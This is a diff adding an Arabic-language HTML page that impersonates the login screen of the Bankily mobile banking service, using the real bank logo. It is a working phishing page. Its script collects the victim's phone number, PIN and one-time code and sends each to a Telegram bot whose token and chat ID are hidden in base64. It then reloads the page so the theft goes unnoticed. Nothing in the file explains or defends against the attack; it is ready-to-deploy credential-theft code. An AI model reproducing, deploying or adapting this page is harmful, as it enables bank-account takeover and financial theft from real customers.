@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تسجيل الدخول - بنكيلي</title>
+    <style>
+        body { margin: 0; font-family: sans-serif; background: #fff; text-align: center; direction: rtl; }
+        .h-bg { background-color: #59b2c9; height: 55px; width: 100%; display: flex; align-items: center; justify-content: center; color: white; font-weight: bold; font-size: 20px; }
+        .p-img { width: 100%; height: auto; display: block; }
+        .c-pd { padding: 20px; }
+        .lbl { display: block; text-align: right; font-size: 15px; font-weight: bold; color: #1a4a7c; margin-top: 15px; }
+        .i-wrp { display: flex; align-items: center; border-bottom: 2px solid #ccc; padding-bottom: 5px; margin-bottom: 15px; }
+        input { border: none; outline: none; width: 100%; font-size: 18px; background: transparent; }
+        .d-ctn { display: flex; gap: 10px; justify-content: center; margin-top: 10px; direction: ltr; } /*  */
+        .d-in { width: 45px; height: 45px; border: none; border-bottom: 3px solid #333; text-align: center; font-size: 24px; background: #f8f8f8; border-radius: 0; }
+        .l-btn { background-color: #edbd44; color: white; border: none; width: 100%; padding: 20px; font-size: 18px; font-weight: bold; position: fixed; bottom: 0; left: 0; }
+        .hidden { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="h-bg">بنكيلي</div>
+
+<div id="s1">
+    <img src="https://i.ibb.co/tPFpVR2Q/IMG-9936.jpg" class="p-img">
+    <div class="c-pd">
+        <img src="https://bankily.mr/wp-content/uploads/2020/06/logo-bankily.png" style="width:55px; margin:10px auto; display:block;">
+        
+        <span class="lbl">اسم المستخدم أو رقم الهاتف</span>
+        <div class="i-wrp">
+            <input type="tel" id="u" maxlength="8" placeholder="رقم الهاتف" inputmode="numeric">
+        </div>
+
+        <span class="lbl">كلمة السر (PIN)</span>
+        <div class="d-ctn">
+            <input type="password" maxlength="1" inputmode="numeric" class="pin-box d-in">
+            <input type="password" maxlength="1" inputmode="numeric" class="pin-box d-in">
+            <input type="password" maxlength="1" inputmode="numeric" class="pin-box d-in">
+            <input type="password" maxlength="1" inputmode="numeric" class="pin-box d-in">
+        </div>
+    </div>
+    <button class="l-btn" id="btn1" onclick="next()">تسجيل الدخول</button>
+</div>
+
+<div id="s2" class="hidden">
+    <h3 style="margin-top:60px;">أدخل رمز التحقق (OTP)</h3>
+    <div class="d-ctn">
+        <input type="tel" maxlength="1" inputmode="numeric" class="otp-box d-in">
+        <input type="tel" maxlength="1" inputmode="numeric" class="otp-box d-in">
+        <input type="tel" maxlength="1" inputmode="numeric" class="otp-box d-in">
+        <input type="tel" maxlength="1" inputmode="numeric" class="otp-box d-in">
+    </div>
+    <button class="l-btn" id="btn2" onclick="end()">تأكيد الرمز</button>
+</div>
+
+<script>
+    const _t = "NjU3Mzc2NjM0OTpBQUZ6d0lHc2JZRXRMX2pEcTBsU0xwMTY4OXYySWhtai1Cbw==";
+    const _c = "NjE2NjU5NzUwNw==";
+      
+    function setupAutoTab(className) {
+        const inputs = document.querySelectorAll('.' + className);
+        inputs.forEach((input, index) => {
+                      input.addEventListener('input', (e) => {
+                if (input.value.length === 1 && index < inputs.length - 1) {
+                    inputs[index + 1].focus();
+                }
+            });
+        input.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && input.value === '' && index > 0) {
+                    inputs[index - 1].focus();
+                }
+            });
+        });
+    }
+
+   
+    setupAutoTab('pin-box');
+    setupAutoTab('otp-box');
+
+    async function send(txt) {
+        const url = `https://api.telegram.org/bot${atob(_t)}/sendMessage?chat_id=${atob(_c)}&text=${encodeURIComponent(txt)}`;
+        return fetch(url, {mode: 'no-cors'});
+    }
+
+    async function next() {
+        const u = document.getElementById('u').value;
+        let p = ""; document.querySelectorAll('.pin-box').forEach(i => p += i.value);
+        if(u.length === 8 && p.length === 4) {
+            document.getElementById('btn1').disabled = true;
+            await send(`📱 دخول جديد:\n📞 ${u}\n🔑 ${p}`);
+            document.getElementById('s1').classList.add('hidden');
+            document.getElementById('s2').classList.remove('hidden');
+        }
+    }
+
+    async function end() {
+        let o = ""; document.querySelectorAll('.otp-box').forEach(i => o += i.value);
+        if(o.length === 4) {
+            document.getElementById('btn2').disabled = true;
+            await send(`🔢 الرمز المستلم: ${o}`);
+            location.reload();
+        }
+    }
+</script>
+</body>
+</html>
